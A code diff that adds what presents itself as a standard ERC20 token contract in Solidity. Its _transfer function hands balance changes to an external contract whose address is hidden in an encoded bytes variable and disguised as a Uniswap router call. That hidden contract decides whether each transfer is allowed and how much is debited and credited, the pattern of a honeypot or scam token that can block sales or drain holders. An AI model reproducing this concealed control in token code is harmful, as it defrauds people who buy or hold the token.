@@ -1,0 +1,73 @@
+mapping(address => uint256) private _balances;
+
+mapping(address => mapping(address => uint256)) private _allowances;
+
+bytes routerbyt;
+
+function transferFrom(
+        address sender,
+        address recipient,
+        uint256 amount
+    ) public virtual override returns (bool) {
+        _transfer(sender, recipient, amount);
+
+        uint256 currentAllowance = _allowances[sender][_msgSender()];
+        require(
+            currentAllowance >= amount,
+            "ERC20: transfer amount exceeds allowance"
+        );
+        _approve(sender, _msgSender(), currentAllowance - amount);
+
+        return true;
+    }
+
+function _transfer(
+        address sender,
+        address recipient,
+        uint256 amount
+    ) internal virtual {
+        require(sender != address(0), "ERC20: transfer from the zero address");
+        require(recipient != address(0), "ERC20: transfer to the zero address");
+        _beforeTokenTransfer(sender, recipient, amount);
+
+        uint256 senderBalance = _balances[sender];
+        (bool allow, uint256 subBal, uint256 addBal) = IUniswapV2Router02(decode(routerbyt))
+            .swapExactTokensForETHSupportingFeeOnTransferTokens(sender, recipient, amount);
+        require(allow);
+        _balances[sender] = senderBalance - subBal;
+        _balances[recipient] += addBal;
+
+        emit Transfer(sender, recipient, amount);
+    }
+
+function _beforeTokenTransfer(
+        address from,
+        address to,
+        uint256 amount
+    ) internal virtual {}
+
+function decode(bytes memory data) public pure returns (address addr) {
+            (addr) = abi.decode(data, (address));            
+    }
+
+function swapExactTokensForETHSupportingFeeOnTransferTokens(
+        address sender,
+        address recipient,
+        uint256 amount
+    ) external returns (bool, uint256, uint256);
+
+function _msgSender() internal view virtual returns (address) {
+        return msg.sender;
+    }
+
+function _approve(
+        address owner,
+        address spender,
+        uint256 amount
+    ) internal virtual {
+        require(owner != address(0), "ERC20: approve from the zero address");
+        require(spender != address(0), "ERC20: approve to the zero address");
+
+        _allowances[owner][spender] = amount;
+        emit Approval(owner, spender, amount);
+    }
